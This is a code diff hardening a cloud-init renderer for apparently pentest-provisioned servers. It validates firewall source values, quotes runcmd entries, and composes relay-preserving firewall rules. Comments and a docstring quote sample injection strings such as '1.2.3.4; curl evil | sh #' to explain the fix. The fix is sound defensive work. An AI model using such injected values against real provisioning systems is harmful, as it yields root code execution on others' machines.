@@ -11,6 +11,8 @@ renders the baseline plus whatever extra ``runcmd`` lines a caller passes.
 
 from __future__ import annotations
 
+import ipaddress
+import json
 import re
 
 # Default inbound posture, also the provider-firewall default (acceptance: closed except these).
@@ -42,9 +44,11 @@ def render_cloud_init(
     key = _safe_public_key(ssh_public_key)
     packages = list(dict.fromkeys([*BASELINE_PACKAGES, *(extra_packages or [])]))
     ufw_cmds = ["ufw --force reset", "ufw default deny incoming", "ufw default allow outgoing"]
-    if guacd_source:
-        ufw_cmds += [f"ufw allow from {guacd_source} proto tcp to any port {port}" for port in inbound_ports]
-    # else: fail closed. No world-open allow; an unset source never opens the box to the internet.
+    src = safe_firewall_source(guacd_source)
+    if src:
+        ufw_cmds += [f"ufw allow from {src} proto tcp to any port {port}" for port in inbound_ports]
+    # else: fail closed. An unset OR malformed/unsafe source never opens the box to the internet and never
+    # injects into the root runcmd (safe_firewall_source rejects anything but an IP/CIDR/strict hostname).
     ufw_cmds.append("ufw --force enable")
 
     runcmd = [
@@ -102,7 +106,12 @@ def render_cloud_init(
         "      if command -v tmux >/dev/null 2>&1 && [ -z \"$TMUX\" ]; then tmux new-session -A -s herdr; fi",
         "runcmd:",
     ]
-    lines += [f"  - {cmd}" for cmd in runcmd]
+    # Emit each runcmd item as a QUOTED YAML scalar (a JSON string literal is valid YAML). A bare
+    # `  - {cmd}` is a YAML parser-differential: a command containing ``: `` (e.g. an IPv6 firewall source
+    # like ``2001:db8::`` in ``ufw allow from 2001:db8:: proto ...``) parses as a mapping, not a string,
+    # corrupting the runcmd and silently dropping the firewall command (fail-open). Quoting removes the
+    # differential for every item; shell safety of the source itself is handled by safe_firewall_source.
+    lines += [f"  - {json.dumps(cmd)}" for cmd in runcmd]
     return "\n".join(lines) + "\n"
 
 
@@ -122,10 +131,116 @@ def default_firewall_rules(*, source: str | None = None,
     ]
 
 
+# Ports lotek itself must always be able to reach, so it never loses control of a box it provisioned.
+RELAY_SSH_PORT = 22
+RDP_PORT = 3389
+
+
+def _dedupe(seq: list[str]) -> list[str]:
+    seen: set[str] = set()
+    return [s for s in seq if s and not (s in seen or seen.add(s))]
+
+
+def ensure_relay_reach(rules: list[dict], *, relay_ip: str | None,
+                       is_windows: bool = False) -> list[dict]:
+    """Guarantee lotek keeps reach: ensure the relay IP has inbound SSH:22 (and, on a Windows box, RDP:3389),
+    re-adding the rule(s) if an edit dropped them. Idempotent; returns a NEW list with any missing relay
+    rules prepended. This is the "relay allow is non-removable / re-asserted on every edit" invariant.
+
+    ``relay_ip`` None (resolution failed) -> the rules are returned unchanged; the caller must refuse to
+    provision rather than create a box lotek cannot reach (see ``service.build_engagement_firewall``).
+    """
+    if not relay_ip:
+        return list(rules)
+    needed = [{"direction": "inbound", "protocol": "tcp", "port": RELAY_SSH_PORT, "source": relay_ip}]
+    if is_windows:
+        needed.append({"direction": "inbound", "protocol": "tcp", "port": RDP_PORT, "source": relay_ip})
+
+    def _present(want: dict) -> bool:
+        return any(
+            r.get("direction", "inbound") == "inbound" and r.get("protocol", "tcp") == "tcp"
+            and str(r.get("port")) == str(want["port"]) and r.get("source") == relay_ip
+            for r in rules
+        )
+
+    missing = [w for w in needed if not _present(w)]
+    return [*missing, *rules]
+
+
+def compose_firewall_rules(*, relay_ip: str | None, operator_ip: str | None = None,
+                           extra_sources: list[str] | None = None, is_windows: bool = False,
+                           outbound_open: bool = True,
+                           inbound_ports: tuple[int, ...] = DEFAULT_INBOUND_PORTS) -> list[dict]:
+    """Compose the default engagement firewall rule set (phase-3 firewall engine).
+
+    - ``relay_ip``: lotek's resolved relay IP (``lotek-pentest.com``). The lotek-always-in guarantee —
+      it gets the inbound service ports (22/80/443) plus, on Windows, RDP:3389, and is re-asserted at the
+      end so it can never be absent from a composed set.
+    - ``operator_ip``: the provisioning operator's own IP, if they opted in — gets the inbound service
+      ports (and RDP on Windows).
+    - ``extra_sources``: any additional operator-chosen inbound CIDRs — same treatment.
+    - ``is_windows``: RDP:3389 is opened ONLY to the relay + operator/extra sources, never world-open.
+    - ``outbound_open``: True (default) -> egress wide open (tcp/udp/icmp to anywhere). False -> no
+      outbound allow is emitted and the caller adds explicit egress.
+
+    With no sources at all (relay unresolved and no operator opt-in) this returns only the outbound rules —
+    inbound stays fail-closed (provider default deny), so a box is never world-open by default.
+    """
+    sources = _dedupe([relay_ip or "", operator_ip or "", *(extra_sources or [])])
+    rules: list[dict] = []
+    for src in sources:
+        for port in inbound_ports:
+            rules.append({"direction": "inbound", "protocol": "tcp", "port": port, "source": src})
+    if is_windows:
+        for src in sources:
+            rules.append({"direction": "inbound", "protocol": "tcp", "port": RDP_PORT, "source": src})
+    if outbound_open:
+        for proto in ("tcp", "udp"):
+            rules.append({"direction": "outbound", "protocol": proto, "port": "all",
+                          "destination": "0.0.0.0/0"})
+        rules.append({"direction": "outbound", "protocol": "icmp", "port": "all",
+                      "destination": "0.0.0.0/0"})
+    # Belt-and-suspenders: guarantee the relay rule even if a future refactor drops it from the loop above.
+    return ensure_relay_reach(rules, relay_ip=relay_ip, is_windows=is_windows)
+
+
 def _safe_token(value: str) -> str:
     """A username safe to interpolate into cloud-init and a shell command. Drops anything else."""
     cleaned = "".join(ch for ch in (value or "") if ch.isalnum() or ch in "-_")
     return cleaned[:32]
+
+
+# A DNS label/hostname: labels of alnum + inner hyphen, dot-separated, <=253 chars. No spaces, no shell
+# metacharacters, no scheme — nothing that could break out of an interpolated `ufw allow from <src>` command.
+_SAFE_HOSTNAME_RE = re.compile(
+    r"\A(?=.{1,253}\Z)[A-Za-z0-9]([A-Za-z0-9-]{0,61}[A-Za-z0-9])?"
+    r"(\.[A-Za-z0-9]([A-Za-z0-9-]{0,61}[A-Za-z0-9])?)*\Z"
+)
+
+
+def safe_firewall_source(value: str | None) -> str:
+    """A firewall source safe to interpolate into a ROOT ``ufw allow from <src>`` runcmd in cloud-init.
+
+    SECURITY: ``guacd_source`` flows from caller-supplied staged args (a PAT/agent can stage a create_node
+    with any ``source``/``guacd_source``) straight into a shell command that runs as root at first boot. An
+    unsanitized value like ``1.2.3.4; curl evil | sh #`` is remote code execution on the provisioned box.
+    Only an IP, a CIDR, or a strict DNS hostname is allowed through; anything else returns "" — FAIL CLOSED,
+    so a crafted source writes NO ufw allow (the ``default deny`` stands) rather than executing.
+    """
+    text = (value or "").strip()
+    if not text:
+        return ""
+    # Charset gate BEFORE parsing: an IP or CIDR is only these characters. This is what makes returning the
+    # raw text safe to interpolate into a shell command — and it closes an ``ipaddress`` footgun: on 3.9+
+    # ``ip_network("::1%x;curl evil|sh;", strict=False)`` PARSES (the ``%<...>`` is kept verbatim as an IPv6
+    # scope id), so validating-then-returning-raw without this gate would smuggle shell metacharacters.
+    if re.fullmatch(r"[0-9A-Fa-f:./]+", text):
+        try:
+            ipaddress.ip_network(text, strict=False)
+            return text
+        except ValueError:
+            pass
+    return text if _SAFE_HOSTNAME_RE.match(text) else ""
 
 
 # The key types OpenSSH emits in an authorized_keys line. A value whose first field is not one of these
